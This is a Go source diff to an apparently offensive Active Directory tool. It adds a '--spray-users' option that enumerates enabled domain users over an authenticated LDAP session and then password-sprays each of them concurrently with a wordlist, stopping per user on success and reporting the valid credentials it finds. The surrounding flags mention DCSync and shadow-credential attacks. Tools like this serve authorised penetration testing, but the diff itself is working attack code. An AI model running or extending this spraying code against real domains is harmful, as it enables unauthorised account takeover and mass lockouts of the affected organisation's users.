@@ -27,6 +27,7 @@ var (
 
 	ldapEnumUsers            bool
 	ldapExportUsers          string
+	ldapSprayUsers           string
 	ldapRoastOut             string
 	ldapEnumGroups           bool
 	ldapEnumDCs              bool
@@ -95,6 +96,55 @@ func newLDAPSession(host string, port int, domain, username, password, hash stri
 			ldap.KerberosAuth{AESKey: ldapAESKey, CCache: ldapCCache, Kirbi: ldapKirbi, Keytab: ldapKeytab})
 	}
 	return ldap.NewSession(host, port, domain, username, password, hash, useTLS)
+}
+
+// sprayLDAPFromEnum enumerates domain users over the authenticated session, then
+// password-sprays them over LDAP with the --spray-users wordlist, reusing the
+// shared spray handling (stop per user on success, stats, --out-valid/--jsonl).
+// Disabled accounts are skipped. Non-Kerberos binds only (one secret per user).
+func sprayLDAPFromEnum(out *core.OutputBuffer, target string, port int, session *ldap.Session) {
+	users, err := ldapenum.EnumUsers(session)
+	if err != nil {
+		out.Failure(fmt.Sprintf("[Spray] %s", err.Error()))
+		return
+	}
+	passwords, err := core.ReadWordlist(ldapSprayUsers)
+	if err != nil {
+		out.Failure(fmt.Sprintf("[Spray] %s", err.Error()))
+		return
+	}
+	var jobs []core.Job
+	for _, u := range users {
+		if !u.IsEnabled() {
+			continue
+		}
+		for _, p := range passwords {
+			jobs = append(jobs, core.Job{Target: target, Cred: core.Credential{Username: u.SAMAccountName, Password: p}})
+		}
+	}
+	out.Section(fmt.Sprintf("LDAP spray of enumerated users (%d attempts)", len(jobs)), len(jobs))
+	out.Flush()
+
+	stats := &core.SprayStats{}
+	found := core.NewSuccessSet()
+	core.RunConcurrent(jobs, Threads, func(j core.Job) {
+		o := &core.OutputBuffer{}
+		if found.Found(j.Target, j.Cred.Username) {
+			return
+		}
+		sess, err := newLDAPSession(j.Target, port, ldapDomain, j.Cred.Username, j.Cred.Password, "", ldapTLS)
+		if err == nil {
+			err = sess.Connect()
+			if err == nil {
+				sess.Close()
+			}
+		}
+		handleSprayResult(o, stats, found, "ldap", j, ldapDomain, err)
+		o.Flush()
+	})
+	if !JSONL {
+		core.Info(stats.Line())
+	}
 }
 
 var ldapCmd = &cobra.Command{
@@ -236,6 +286,10 @@ func runLDAP(cmd *cobra.Command, args []string) {
 					}
 				}
 			}
+		}
+
+		if ldapSprayUsers != "" {
+			sprayLDAPFromEnum(out, job.Target, effectivePort, session)
 		}
 
 		if ldapEnumGroups {
@@ -868,6 +922,7 @@ func init() {
 
 	ldapCmd.Flags().BoolVar(&ldapEnumUsers, "users", false, "Enumerate users")
 	ldapCmd.Flags().StringVar(&ldapExportUsers, "export-users", "", "Enumerate users and append their SAMAccountName to this file, one per line (implies --users)")
+	ldapCmd.Flags().StringVar(&ldapSprayUsers, "spray-users", "", "Enumerate domain users (needs a valid bind) then password-spray them over LDAP with this password/wordlist")
 	ldapCmd.Flags().BoolVar(&ldapEnumGroups, "groups", false, "Enumerate groups")
 	ldapCmd.Flags().BoolVar(&ldapEnumDCs, "dcs", false, "Enumerate domain controllers")
 	ldapCmd.Flags().BoolVar(&ldapEnumAdmins, "admins", false, "Enumerate domain admins")
@@ -876,7 +931,7 @@ func init() {
 	ldapCmd.Flags().BoolVar(&ldapEnumTrusts, "trusts", false, "Enumerate domain trusts")
 	ldapCmd.Flags().BoolVar(&ldapEnumGPOs, "gpos", false, "Enumerate Group Policy Objects")
 	ldapCmd.Flags().BoolVar(&ldapEnumOUs, "ous", false, "Enumerate Organizational Units")
-	for _, f := range []string{"users", "export-users", "groups", "dcs", "admins", "computers", "pwd-policy", "trusts", "gpos", "ous"} {
+	for _, f := range []string{"users", "export-users", "spray-users", "groups", "dcs", "admins", "computers", "pwd-policy", "trusts", "gpos", "ous"} {
 		ldapCmd.Flags().SetAnnotation(f, "group", []string{"Enumeration"})
 	}
 
@@ -937,7 +992,6 @@ func init() {
 	for _, f := range []string{"dcsync", "shadow-creds-add"} {
 		ldapCmd.Flags().SetAnnotation(f, "group", []string{"Credential Attacks"})
 	}
-
 
 	rootCmd.AddCommand(ldapCmd)
 }
